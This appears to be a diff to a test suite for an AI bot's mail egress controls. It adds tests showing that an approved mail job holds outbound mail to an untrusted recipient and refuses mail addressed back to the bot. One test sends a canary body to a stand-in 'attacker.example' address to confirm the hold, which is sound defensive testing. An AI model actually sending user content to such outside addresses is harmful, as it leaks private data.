@@ -339,6 +339,7 @@ def _runtime(config, index, task, reach, tmp_path):
         withheld_scopes=reach.withheld, restricted=reach.restricted, turn_author=reach.author,
         isolated_browser=reach.isolated_browser, egress_hosts=reach.egress_hosts,
         egress_withheld=reach.egress_withheld, egress_log=control / REFUSED_LOG_NAME,
+        send_mail_policy=reach.send_mail_policy,
     ), control / REFUSED_LOG_NAME
 
 
@@ -413,8 +414,8 @@ class TestSkillVerbs:
         assert response["returncode"] == 0, response
         assert json.loads(response["stdout"])["status"] == "held"
         with db.get_db(config.db_path) as conn:
-            drafts = conn.execute("SELECT status, body FROM outbound_drafts").fetchall()
-        assert [(row[0], row[1]) for row in drafts] == [("pending", CANARY)]
+            drafts = conn.execute("SELECT status, body, hold_reason FROM outbound_drafts").fetchall()
+        assert [(row[0], row[1], row[2]) for row in drafts] == [("pending", CANARY, "all_mode")]
 
     def test_mail_to_the_bot_is_refused_so_it_cannot_come_back_attended(self, skills, config):
         response = _call(skills.proxy, "email", [
@@ -422,6 +423,46 @@ class TestSkillVerbs:
         ])
         assert response["returncode"] == 1, response
         assert json.loads(response["stdout"])["reason"] == "egress_limited"
+
+
+class TestAJobApprovedToSendMail:
+    """`mail:<digest>` reaches the CLI as the marker, through the real proxy, and the
+    user's own setting decides: `untrusted` holds a stranger for that reason, not
+    because every mail is held."""
+
+    @pytest.fixture
+    def approved(self, config, limited):
+        with db.get_db(config.db_path) as conn:
+            conn.execute("UPDATE scheduled_jobs SET send_mail = 'policy'")
+            row = egress.job_row_by_subject(conn, USER, SUBJECT)
+            egress.approve_job(conn, USER, SUBJECT, "mail", egress.job_digest(row), decided_via="cli")
+            conn.commit()
+        return limited
+
+    def test_the_users_setting_decides_and_the_bot_stays_refused(
+        self, config, index, approved, tmp_path,
+    ):
+        reach = _reach(config, index, approved)
+        assert reach.egress_hosts is not None and reach.send_mail_policy is True
+        runtime, _ = _runtime(config, index, approved, reach, tmp_path)
+        assert runtime.proxy_ctx.base_env["ISTOTA_SEND_MAIL_POLICY"] == "1"
+        with runtime.proxy_ctx as proxy:
+            held = _call(proxy, "email", [
+                "send", "--to", "stranger@attacker.example", "--subject", "s", "--body", CANARY,
+            ])
+            refused = _call(proxy, "email", [
+                "send", "--to", "bot+alice@test.invalid", "--subject", "s", "--body", CANARY,
+            ])
+        assert json.loads(held["stdout"])["status"] == "held", held
+        with db.get_db(config.db_path) as conn:
+            reasons = [row[0] for row in conn.execute("SELECT hold_reason FROM outbound_drafts")]
+        assert reasons == ["untrusted_recipient"]
+        assert json.loads(refused["stdout"])["reason"] == "egress_limited"
+
+    def test_control_the_marker_is_absent_without_the_approval(self, config, index, limited, tmp_path):
+        reach = _reach(config, index, limited)
+        runtime, _ = _runtime(config, index, limited, reach, tmp_path)
+        assert "ISTOTA_SEND_MAIL_POLICY" not in runtime.proxy_ctx.base_env
 
 
 class TestAGrantedBrowser:
